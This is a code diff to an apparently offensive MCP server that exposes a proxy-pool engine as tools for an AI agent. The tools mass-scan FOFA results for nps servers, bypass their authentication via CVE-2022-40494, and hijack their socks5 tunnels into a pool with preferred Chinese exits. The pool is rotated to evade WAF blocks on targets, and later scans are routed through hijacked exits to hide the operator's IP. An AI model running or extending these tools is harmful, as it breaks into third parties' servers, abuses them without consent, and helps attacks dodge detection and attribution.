@@ -4,9 +4,10 @@
 
 把同目录 yuk1_proxy.py（代理池引擎）的核心能力暴露为 MCP tools：
   yuk1_status       池子总览（各池条数 / 10001 监听 / nps 出口归属）
-  yuk1_nps_harvest  nps 源采集（CVE-2022-40494 绕过 → socks5 端到端验证 → 入池）
+  yuk1_nps_harvest  nps 主源采集（默认开启 · CVE-2022-40494 绕过 → socks5 端到端验证 → 入池）
   yuk1_check        对目标验活（写 ok 池；cn_only 含出口归属判定）
   yuk1_fetch        经池出枪（进程内轮转，结构化返回）
+  yuk1_escape       被封一键换出口（含自动 nps 补采）
   yuk1_serve        统一入口(10001)管理：status / start / restart
 
 纪律：stdio 传输层禁写 stdout——代理池函数调用期的一切 print 被重定向捕获。
@@ -71,6 +72,11 @@ def _pid_on(port: int) -> Optional[int]:
 
 def _spawn_serve(port: int) -> dict:
     log = pp.POOL_DIR / f"_serve{port}.log"
+    try:
+        if log.exists() and log.stat().st_size > 5 * 1024 * 1024:
+            log.replace(log.with_name(log.name + ".1"))
+    except Exception:
+        pass
     flags = 0
     if sys.platform == "win32":
         flags = subprocess.DETACHED_PROCESS | subprocess.CREATE_NEW_PROCESS_GROUP
@@ -103,19 +109,19 @@ def yuk1_status() -> dict:
                            "client_remark": v.get("client_remark")} for k, v in meta.items()},
         "serve_10001": {"listening": pid is not None, "pid": pid},
         "blacklist": len(pp._BLACK),
-        "hint": "打国内目标先 yuk1_check(cn_only=True)；缺国内 IP 跑 yuk1_nps_harvest",
+        "hint": "nps 主源默认开启；池空直接 yuk1_nps_harvest(probe=300, skip_fofa=True)；打国内目标先 yuk1_check(cn_only=True)",
     }
 
 
 @mcp.tool()
 def yuk1_nps_harvest(probe: int = 300, skip_fofa: bool = True, keep_all: bool = False,
-                     via: Optional[str] = None) -> dict:
-    """nps 源采集：FOFA 候选 → 鉴权绕过探测 → socks5 隧道枚举 → 端到端验证 → 并入池。
+                     via: Optional[str] = None, fofa_size: int = 3000) -> dict:
+    """nps 主源采集：FOFA 候选 → 鉴权绕过探测 → socks5 隧道枚举 → 端到端验证 → 并入池。
     probe=本轮探测候选主机数（300≈40s）；skip_fofa=True 复用已落盘候选（省 FOFA 额度，
-    候选位置自动轮转、多轮覆盖新面）；keep_all=True 保留非 CN 出口（默认只收国内出口）；
+    无缓存时自动改走 FOFA 拉一次）；keep_all=True 保留非 CN 出口（默认只收国内出口）；
     via=采集链出口（如 "127.0.0.1:10001" 用本地入口转出 / "socks5h://…"），设置后扫描流量
     不暴露本机 IP（推荐填 127.0.0.1:10001，经已有出口扫下一批）。"""
-    entries, log = _quiet(pp.nps_harvest, fofa_size=10000, probe=probe, workers=60,
+    entries, log = _quiet(pp.nps_harvest, fofa_size=fofa_size, probe=probe, workers=60,
                           ep_cap=400, keep_all=keep_all, skip_fofa=skip_fofa, via=via)
     try:
         meta = json.load(open(pp.NPS_META_FILE, encoding="utf-8"))
@@ -139,7 +145,7 @@ def yuk1_check(url: str, cn_only: bool = True, limit: int = 20,
     waf=True 时把拦截页（403/429/验证码等）也算失败——找「真能打该目标」的出口。"""
     alive, log = _quiet(pp.check, url, limit, timeout, 30, cn_only, None, waf)
     if alive and port:
-        (pp.POOL_DIR / f"ok_{port}.txt").write_text("\n".join(alive), encoding="utf-8")
+        pp._write_atomic(pp.POOL_DIR / f"ok_{port}.txt", "\n".join(alive))
     return {"alive": alive, "count": len(alive),
             "written": f"ok_{port}.txt" if alive else None, "log_tail": _tail(log)}
 
@@ -151,21 +157,23 @@ _USE = {}         # 条目 -> 本轮已用次数（同一代理 ≤3 枪）
 def _fetch_core(url: str, method: str = "GET", data=None, headers=None, max_tries: int = 8) -> dict:
     """核心出枪：分层池 → 用量/主机偏好排序 → 轮转；WAF 拦截自动换出口。"""
     host = urllib.parse.urlsplit(url).hostname or url
-    # 分层优先：入口池(最新验活) → 中国池 → 通用池；层内打乱
-    pool, seen = [], set()
+    # 分层优先：入口池(最新验活) → 中国池 → 通用池；层内打乱，层间轮转（死条不占满重试）
+    tiers, seen = [], set()
     for tier in (pp.POOL_DIR / "ok_10001.txt", pp.CN_OK_FILE, pp.OK_FILE):
-        rows = pp.load_file(tier)
-        random.shuffle(rows)
-        for p in rows:
+        rows = []
+        for p in pp.load_file(tier):
             if p not in seen:
                 seen.add(p)
-                pool.append(p)
-    pool = pp.filter_pool(pool)
+                rows.append(p)
+        random.shuffle(rows)
+        tiers.append(rows)
+    pool = pp.filter_pool(pp._interleave(tiers))
     if not pool:
         return {"ok": False, "error": "池为空或全在拉黑期：先 yuk1_check(url) 或 yuk1_nps_harvest()"}
     if all(_USE.get(p, 0) >= 3 for p in pool):
         _USE.clear()   # 全部用满 3 枪 → 新一轮
-    pool.sort(key=lambda p: _USE.get(p, 0))
+    # 用量优先；同用量下 nps 主源（socks5h://）置前
+    pool.sort(key=lambda p: (_USE.get(p, 0), 0 if p.startswith("socks5") else 1))
     pref = _HOST_PREF.get(host)
     if pref and pref in pool:
         pool.remove(pref)
@@ -235,7 +243,7 @@ def yuk1_escape(url: str, method: str = "GET", data: Optional[str] = None,
     alive, _ = _quiet(pp.check, url, 12, 6, 30, True, None, True)
     trace.append({"stage": "waf_check", "alive_for_target": len(alive)})
     if alive:
-        (pp.POOL_DIR / "ok_10001.txt").write_text("\n".join(alive), encoding="utf-8")
+        pp._write_atomic(pp.POOL_DIR / "ok_10001.txt", "\n".join(alive))
         r = _fetch_core(url, method, data, headers)
         trace.append({"stage": "pool_rotate_2", "ok": r.get("ok"), "status": r.get("status")})
         if r.get("ok"):
@@ -243,14 +251,14 @@ def yuk1_escape(url: str, method: str = "GET", data: Optional[str] = None,
             return r
     if allow_harvest:
         via = "127.0.0.1:10001" if _listening(10001) else None
-        entries, _ = _quiet(pp.nps_harvest, fofa_size=10000, probe=200, workers=60,
+        entries, _ = _quiet(pp.nps_harvest, fofa_size=3000, probe=200, workers=60,
                             ep_cap=200, keep_all=False, skip_fofa=True, via=via)
         trace.append({"stage": "harvest", "via": via or "直连", "usable": len(entries)})
         if entries:
             alive2, _ = _quiet(pp.check, url, 12, 6, 30, True, None, True)
             trace.append({"stage": "harvest_check", "alive_for_target": len(alive2)})
             if alive2:
-                (pp.POOL_DIR / "ok_10001.txt").write_text("\n".join(alive2), encoding="utf-8")
+                pp._write_atomic(pp.POOL_DIR / "ok_10001.txt", "\n".join(alive2))
                 r = _fetch_core(url, method, data, headers)
     r["trace"] = trace
     return r
